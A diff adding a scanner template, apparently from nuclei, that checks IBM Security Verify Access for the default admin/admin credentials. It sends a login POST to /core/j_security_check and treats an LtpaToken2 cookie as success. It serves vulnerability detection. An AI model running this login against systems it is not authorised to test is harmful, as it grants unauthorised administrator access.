@@ -1,0 +1,46 @@
+id: ibm-security-verify-default-login
+name: IBM Security Verify Access - Default Login
+author: johnk3r
+severity: high
+description: IBM Security Verify Access default admin credentials were discovered. An unauthenticated, remote attacker can exploit this gain privileged or administrator access to the system.
+tags:
+- ibm
+- default-login
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  - 'POST /core/j_security_check HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    j_username={{username}}&j_password={{password}}&commit=&locale=en&_method=PUT'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - admin
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - len(body) == 0
+    - status_code == 302
+    - contains(set_cookie, 'LtpaToken2')
